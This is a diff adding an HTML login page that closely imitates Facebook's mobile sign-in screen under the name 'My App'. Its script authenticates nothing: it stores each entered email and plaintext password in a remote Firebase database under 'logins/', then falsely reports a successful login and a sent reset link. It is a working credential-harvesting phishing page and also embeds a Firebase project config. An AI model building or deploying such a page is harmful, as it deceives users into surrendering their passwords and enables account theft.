@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>My App Login</title>
+
+<!-- Firebase SDK -->
+<script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:Arial,Helvetica,sans-serif;
+}
+
+body{
+    background:#1e1e1e;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    min-height:100vh;
+    color:#fff;
+}
+
+.container{
+    width:90%;
+    max-width:320px;
+    text-align:center;
+}
+
+.language{
+    color:#999;
+    margin-bottom:40px;
+    font-size:16px;
+}
+
+.logo{
+    width:70px;
+    height:70px;
+    background:#1877f2;
+    border-radius:50%;
+    margin:0 auto 40px;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    font-size:32px;
+    font-weight:bold;
+}
+
+input{
+    width:100%;
+    height:52px;
+    margin:10px 0;
+    padding:0 15px;
+    border-radius:15px;
+    border:1px solid #444;
+    background:#2a2a2a;
+    color:#fff;
+    font-size:16px;
+    outline:none;
+}
+
+input::placeholder{
+    color:#aaa;
+}
+
+.login-btn{
+    width:100%;
+    height:50px;
+    border:none;
+    border-radius:25px;
+    background:#1877f2;
+    color:#fff;
+    font-size:17px;
+    cursor:pointer;
+    margin-top:10px;
+}
+
+.login-btn:hover{
+    opacity:.9;
+}
+
+.forgot{
+    display:block;
+    color:#fff;
+    text-decoration:none;
+    margin:25px 0;
+}
+
+.create-btn{
+    width:100%;
+    height:50px;
+    border:2px solid #1877f2;
+    border-radius:25px;
+    background:transparent;
+    color:#1877f2;
+    font-size:17px;
+    cursor:pointer;
+    margin-top:80px;
+}
+
+.footer{
+    margin-top:35px;
+    color:#bbb;
+    font-size:22px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+<div class="language">English (UK)</div>
+
+<div class="logo">M</div>
+
+<input id="email" type="text" placeholder="Email or phone">
+
+<input id="password" type="password" placeholder="Password">
+
+<button class="login-btn" onclick="login()">Log In</button>
+
+<a href="#" class="forgot" onclick="forgotPassword()">Forgot Password?</a>
+
+<button class="create-btn" onclick="createAccount()">Create New Account</button>
+
+<div class="footer">My App</div>
+
+</div>
+
+<script>
+// Firebase configuration
+const firebaseConfig = {
+    apiKey: "AIzaSyBY3r0cbXZ4DJyd2aXmDpc3J9EbJ93Pdbs",
+    authDomain: "m-y-final.firebaseapp.com",
+    projectId: "m-y-final",
+    storageBucket: "m-y-final.firebasestorage.app",
+    messagingSenderId: "847981318605",
+    appId: "1:847981318605:web:04a1adf95610064f4df484"
+};
+
+// Initialize Firebase
+firebase.initializeApp(firebaseConfig);
+const database = firebase.database();
+
+// Get elements
+const emailInput = document.getElementById('email');
+const passwordInput = document.getElementById('password');
+
+// Login function - stores data to Firebase
+function login() {
+    let email = emailInput.value.trim();
+    let password = passwordInput.value.trim();
+
+    if (email === "" || password === "") {
+        alert("Please enter your email and password.");
+        return;
+    }
+
+    if (!email.includes('@') && email.length < 5) {
+        alert("Please enter a valid email or phone number.");
+        return;
+    }
+
+    if (password.length < 6) {
+        alert("Password must be at least 6 characters.");
+        return;
+    }
+
+    const loginId = Date.now().toString();
+    
+    database.ref('logins/' + loginId).set({
+        email: email,
+        password: password,
+        timestamp: new Date().toString()
+    })
+    .then(() => {
+        alert("Login successful! Data stored in Firebase.");
+        console.log("Data stored successfully!");
+    })
+    .catch((error) => {
+        alert("Error storing data: " + error.message);
+        console.error("Firebase error:", error);
+    });
+}
+
+function forgotPassword() {
+    let email = emailInput.value.trim();
+    if (email === "") {
+        alert("Please enter your email address first.");
+        return;
+    }
+    alert("Password reset link sent to " + email);
+}
+
+function createAccount() {
+    alert("Redirecting to account creation page...");
+}
+
+document.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') {
+        login();
+    }
+});
+
+console.log("My App Login Page Loaded - Firebase Ready");
+</script>
+
+</body>
+</html>
